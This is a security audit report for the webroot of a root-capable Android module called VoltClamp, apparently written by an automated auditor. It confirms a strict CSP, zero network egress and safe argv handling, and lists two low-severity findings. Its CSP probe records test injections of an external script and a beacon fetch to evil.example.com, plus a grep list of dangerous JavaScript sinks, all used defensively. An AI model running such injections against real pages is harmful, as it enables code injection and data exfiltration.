@@ -1,0 +1,164 @@
+ADVERSARIAL AUDIT — Surface 3 of 4: WEBROOT TRUST BOUNDARY
+VoltClamp v1.0.0  |  Auditor: SecurityAuditor_3
+Scope: module/webroot/** (shipped), web/src + web build config + deps, root package.json,
+dist/voltclamp-v1.0.0.zip. Out of scope (other auditors): vc shell injection, safety
+clamps, boot/uninstall.
+
+========================================================================
+SURFACE & SETUP
+========================================================================
+The WebView hosts a root-capable bridge (spawn("vc", …) → root), so any code that runs
+in the webroot runs against root. Objective: prove the webroot is fully offline,
+self-contained, and cannot load or execute remote/injected code.
+
+Setup / how it was exercised (NOT read-only):
+ - Unzipped dist/voltclamp-v1.0.0.zip → /tmp/distcheck; diffed its webroot against the
+   on-disk module/webroot (byte-for-byte, SHA-256 per file).
+ - Grepped the SHIPPED minified bundle (module/webroot/assets/index-BVOOgzEb.js + .css)
+   AND the TypeScript source (web/src/**) for every dangerous sink.
+ - Served the SHIPPED webroot with `python3 -m http.server 8099` and loaded it under
+   headless Chromium (Playwright) capturing ALL network requests, console, pageerror,
+   and securitypolicyviolation events (security/netcapture.mjs).
+ - Ran a CSP-enforcement probe injecting inline script / external script / eval /
+   external fetch into the live page and recorded what the browser blocked
+   (security/cspprobe.mjs).
+ - `npm audit` in web/; verified lockfile committed & pinned.
+No login/DB needed — this surface has no auth or persistence of its own.
+
+========================================================================
+MUSTs — CONFIRMED vs BROKEN
+========================================================================
+[CONFIRMED] M10 — Fully offline, self-contained webroot; zero network egress at runtime.
+[CONFIRMED] B5  — Strict CSP present AND effective; navigation/egress locked.
+[CONFIRMED] M11 — No eval / new Function / inline handlers / dynamic innerHTML in bundle.
+[CONFIRMED] B1 (JS half) — argv[] array + allowlist-encode of every dynamic token; no
+            string concatenation of user values into a command.
+[PARTIAL ]  S7  — deps pinned via lockfile + clean audit CONFIRMED; webroot SHA-256
+            integrity manifest is ABSENT (see LOW-2).
+Nothing in this surface is BROKEN. No Critical/High findings.
+
+========================================================================
+EXPLOITED / CONFIRMED FINDINGS
+========================================================================
+None at Critical/High/Medium. Two Low (hardening / defence-in-depth) findings follow.
+
+------------------------------------------------------------------------
+LOW-1 — CSP omits `frame-ancestors 'none'` (has `form-action 'none'` instead)
+------------------------------------------------------------------------
+Where: module/webroot/index.html:7-10 (and identical in dist zip).
+Shipped CSP (verbatim):
+  default-src 'self'; script-src 'self'; style-src 'self'; img-src 'self' data:;
+  font-src 'self'; connect-src 'none'; object-src 'none'; base-uri 'none';
+  form-action 'none'
+The brief's target set names `frame-ancestors 'none'`; it is not present.
+Impact / reality check: LOW — per the CSP spec, `frame-ancestors` is IGNORED when
+delivered in a <meta> tag (it is header-only), and this webroot is served by the
+KernelSU/MMRL manager WebView with no HTTP layer to set a header. The page loads as the
+top document in the manager WebView, not framed by a remote origin, so clickjacking-via-
+framing is not a realistic threat here. This is a documentation/defence gap, not an
+exploit. `default-src 'self'` already restricts any child frame to self.
+Fix: if the host can set response headers, add `Content-Security-Policy: frame-ancestors
+'none'` there; otherwise document that meta-CSP cannot carry it and rely on the WebView
+being non-embeddable. Optionally add `frame-src 'none'` to the meta for explicitness.
+
+------------------------------------------------------------------------
+LOW-2 — No webroot integrity manifest (SHA-256) verified at launch (S7)
+------------------------------------------------------------------------
+Where: dist zip + module/webroot — searched for any sha256/integrity/manifest artifact;
+none exists that covers the webroot files.
+Impact: LOW (from this surface). The webroot is root-adjacent; a tampered index.html /
+assets/*.js swapped on-device would run in the root-capable WebView. The web layer does
+not detect this. NOTE: actual boot-time verification is Surface 4's (config integrity)
+territory — flagged here only because S7 asks for a webroot SHA-256 manifest and there
+is none. I did verify the SHIPPED files are internally consistent (zip == module/webroot,
+byte-identical, hashes below), but nothing checks them at launch.
+Fix: emit a signed SHA-256 manifest of webroot/** at build and verify it in the module's
+launch path before exposing the bridge.
+
+------------------------------------------------------------------------
+INFO — package.json uses caret ranges (not exact pins) — mitigated by lockfile
+------------------------------------------------------------------------
+web/package.json declares "kernelsu":"^3.0.2", "uplot":"^1.6.32", "vite":"^8.1.1",
+"typescript":"~6.0.2". Lockfile (web/package-lock.json, committed) pins exact resolved
+versions, so reproducible builds hold. Recommend exact pins in the manifest as
+defence-in-depth. Not a vulnerability.
+
+========================================================================
+ATTEMPTED & SAFE (attacks actually run that FAILED — genuine coverage)
+========================================================================
+1) Dangerous-sink grep of SHIPPED bundle (module/webroot/assets/index-BVOOgzEb.js):
+   eval(=0  new Function=0  innerHTML=0  outerHTML=0  document.write=0
+   insertAdjacentHTML=0  import(=0  XMLHttpRequest=0  WebSocket=0  EventSource=0
+   sendBeacon=0  localStorage=0  sourceMappingURL=0  googleapis/unpkg/jsdelivr=0
+   fetch(=1  http://=2
+   - The single fetch( is Vite's modulepreload polyfill; it only iterates
+     link[rel="modulepreload"], and index.html ships NONE, so it never fires (proven at
+     runtime, item 3). The 2 http:// are XML namespace URIs
+     (http://www.w3.org/2000/svg, .../1999/xlink), not network fetches.
+   - CSS (index-DKm6cpWg.css): url() references are ONLY the three local
+     jetbrains-mono woff2 files; no @import, no external/CDN/web-font URL.
+   - Source (web/src/**): all innerHTML mentions are comments asserting its absence;
+     the only "on*=" hits are `[data-tone="amber"]` CSS attribute selectors, not inline
+     handlers. DOM is built via textContent / createTextNode / setAttribute (dom.ts).
+   - No analytics/telemetry/sentry/segment/auto-update/beacon hosts; no ws://; no
+     protocol-relative // URLs in the bundle.
+
+2) CSP parsed & runtime-enforcement PROVEN (security/cspprobe.mjs against served webroot):
+     inline <script> executed?   false        (script-src-elem blocked inline)
+     external <script src=evil>   blocked      (script-src-elem blocked evil.example.com)
+     eval("1+1")                  never ran    (its inline host script was blocked)
+     fetch(https://evil…/beacon)  TypeError: Failed to fetch  (connect-src blocked)
+   Recorded CSP violation events:
+     - script-src-elem blocked inline
+     - script-src-elem blocked https://evil.example.com/x.js
+     - script-src-elem blocked inline
+     - connect-src blocked https://evil.example.com/beacon
+   No 'unsafe-inline', no 'unsafe-eval'; object-src 'none' and base-uri 'none' present.
+
+3) Runtime NETWORK capture (security/netcapture.mjs, waitUntil networkidle + 4s of
+   telemetry polling): total 5 requests, ALL to 127.0.0.1:8099 (self):
+     GET / (document), assets/index-BVOOgzEb.js, assets/index-DKm6cpWg.css,
+     jetbrains-mono-400.woff2, jetbrains-mono-700.woff2.
+   EXTERNAL (non-self) request count: 0.  CSP violations: 0.  Console/pageerror: 0.
+   → Zero network egress at runtime confirmed empirically, not inferred.
+
+4) Bridge command construction (B1 JS half) — web/src/bridge.ts + web/src/vc.ts:
+   - bridge.run(argv,opts) calls assertArgvSafe(argv) (bridge.ts:83-95) which rejects
+     any token not matching TOKEN_RE = /^[A-Za-z0-9._:/-]{1,64}$/ by THROWING a
+     BridgeError BEFORE any native call. Same gate enforced in MockBridge (line 247).
+   - Native call is spawn("vc", argv, { env }) (bridge.ts:150) — argv is an ARRAY;
+     no template/concat of user values into a command string anywhere.
+   - Structured payloads travel via env[VC_BODY_JSON] = JSON.stringify(body)
+     (bridge.ts:130-133), never on the command line, never a file path.
+   - vc.ts places every dynamic value as a discrete array element:
+     vcSet → ["set",key,value]; vcApp → ["app",action,pkg]; vcWakelock →
+     ["wakelock",action,name]; vcNet → ["net",action,pkg]; vcApplyProfile/Save/Delete →
+     [...,name]; bodies via {body}. All flow through the encode gate. Confirmed applied
+     to EVERY dynamic value. (Shell-side handling is Surface 1's.)
+
+5) Ship-integrity: dist zip webroot == module/webroot (diff -rq: IDENTICAL; per-file
+   SHA-256 diff: HASHES MATCH). No *.map source maps in either. No extra/tampered files.
+
+6) Dependency hygiene: web/package-lock.json committed (git ls-files confirms) and pins
+   exact versions. `npm audit`: 0 vulnerabilities (info/low/moderate/high/critical all 0)
+   across 49 deps (3 prod: kernelsu, uplot + transitive; 47 dev). No known CVEs at ship.
+
+========================================================================
+UNVERIFIED
+========================================================================
+- Whether the on-device host WebView sets any HTTP CSP/security header IN ADDITION to
+  the meta tag: cannot inspect the real KernelSU/MMRL WebView here. The meta CSP alone is
+  present and effective (proven above); an added header could only tighten, not weaken.
+- Launch-time integrity verification of webroot files: no such check exists in this
+  surface (see LOW-2); enforcement/boot verification belongs to Surface 4.
+
+========================================================================
+VERDICT
+========================================================================
+FINDINGS (0 Critical, 0 High, 0 Medium, 2 Low) — the webroot trust-boundary MUSTs
+(M10, M11, B5, and the B1 JS-half encode) are all CONFIRMED by real runtime tests:
+strict CSP present and empirically enforced, zero network egress, no dynamic-code sinks,
+argv-array bridge with allowlist encoding, clean pinned deps, and a ship bundle that is
+byte-identical to source. The two Low items (missing frame-ancestors in meta-CSP — spec-
+ignored anyway; and no SHA-256 webroot integrity manifest per S7) are defence-in-depth,
+not exploitable from this surface. This surface is ship-ready.
